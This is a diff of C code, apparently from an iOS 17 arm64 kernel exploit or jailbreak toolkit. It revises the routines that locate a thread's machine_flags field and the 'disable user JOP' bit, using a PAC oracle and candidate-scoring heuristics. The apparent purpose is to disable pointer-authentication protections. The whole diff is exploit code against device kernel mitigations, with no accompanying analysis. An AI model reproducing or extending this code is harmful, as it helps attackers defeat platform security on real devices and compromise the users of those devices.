@@ -887,15 +887,25 @@ static bool rc_try_restore_cached_machine_flags(uint64_t selfThreadAddr, uint64_
     }
     uint32_t off = (uint32_t)savedOff;
     uint32_t mask = (uint32_t)savedMask;
-    if (!rc_validate_machine_flags_slot(selfThreadAddr, selfThreadAddr2, off, mask)) {
+    bool hasJopOff = (off_thread_machine_jop_pid != 0 && off_thread_machine_jop_pid != 0xdeaddead);
+    bool nearJop = !hasJopOff || (off > off_thread_machine_jop_pid && off <= off_thread_machine_jop_pid + 0x40U);
+    if (mask != ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT || !nearJop ||
+        !rc_validate_machine_flags_slot(selfThreadAddr, selfThreadAddr2, off, mask)) {
         return false;
     }
-    if (!pac_probe_ios17_slot_with_mask(off, mask)) {
-        return false;
+    if (pac_probe_ios17_slot_with_mask(off, mask)) {
+        RC_BRIDGE_DIAG("ud-oracle=0x%x/%x", off, mask);
+        RC_DIAG("iOS17 arm64 PAC oracle verified ud-cache off=0x%x bit=0x%x osv=%s",
+                off, mask, osv);
+        return true;
     }
-    RC_BRIDGE_DIAG("ud-oracle=0x%x/%x", off, mask);
-    RC_DIAG("iOS17 arm64 PAC oracle verified ud-cache off=0x%x bit=0x%x osv=%s",
-            off, mask, osv);
+    off_thread_machine_flags = off;
+    g_RC_disableJopMask = mask;
+    g_RC_verifiedMachineFlagsOff = off;
+    g_RC_verifiedMachineFlagsMask = mask;
+    RC_BRIDGE_DIAG("ud-bit0=0x%x/%x", off_thread_machine_flags, g_RC_disableJopMask);
+    RC_DIAG("iOS17 arm64 machine_flags ud-cache off=0x%x bit=0x%x osv=%s",
+            off_thread_machine_flags, g_RC_disableJopMask, osv);
     return true;
 }
 
@@ -1203,6 +1213,45 @@ static bool rc_prepare_ios17_pac_bridge(uint64_t selfThreadAddr, uint64_t selfTh
                                  "%s%s", pPos ? "," : " ", pac_last_probe_diag());
                 if (m > 0) pPos += (size_t)m;
             }
+        }
+    }
+
+    if (nBit0Cands >= 1) {
+        const RcFlagsCand *top = NULL;
+        for (int i = 0; i < nBit0Cands; i++) {
+            const RcFlagsCand *c = &bit0Cands[i];
+            if (c->nearJop && c->zeroMask * 2 >= nSampled) {
+                top = c;
+                break;
+            }
+        }
+        if (!top && nBit0Cands == 1 && (bit0Cands[0].zeroExact >= 2 || bit0Cands[0].zeroMask >= 2 || nSampled <= 2)) {
+            top = &bit0Cands[0];
+        }
+        if (top) {
+            off_thread_machine_flags = top->off;
+            g_RC_disableJopMask = ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT;
+            RC_BRIDGE_DIAG("bit0=0x%x(sw=0x%x,ex=%d/%d,z=%d/%d%s)",
+                           off_thread_machine_flags, top->sw1, top->zeroExact, nSampled,
+                           top->zeroMask, nSampled, probeDiag);
+            RC_DIAG("iOS17 arm64 machine_flags bit0 off=0x%x sw=0x%x ex=%d/%d z=%d/%d%s [%s]",
+                    off_thread_machine_flags, top->sw1, top->zeroExact, nSampled,
+                    top->zeroMask, nSampled, probeDiag, diagSummary);
+            return true;
+        }
+    }
+
+    for (int i = 0; i < nCands; i++) {
+        const RcFlagsCand *c = &cands[i];
+        if (c->mask == ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT && c->nearJop &&
+            c->zeroMask >= 2 && c->zeroMask * 2 >= nSampled) {
+            off_thread_machine_flags = c->off;
+            g_RC_disableJopMask = ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT;
+            RC_BRIDGE_DIAG("rawbit0=0x%x(sw=0x%x,z=%d/%d%s)",
+                           off_thread_machine_flags, c->sw1, c->zeroMask, nSampled, probeDiag);
+            RC_DIAG("iOS17 arm64 machine_flags nearJop-rawbit0 off=0x%x sw=0x%x z=%d/%d%s",
+                    off_thread_machine_flags, c->sw1, c->zeroMask, nSampled, probeDiag);
+            return true;
         }
     }
 
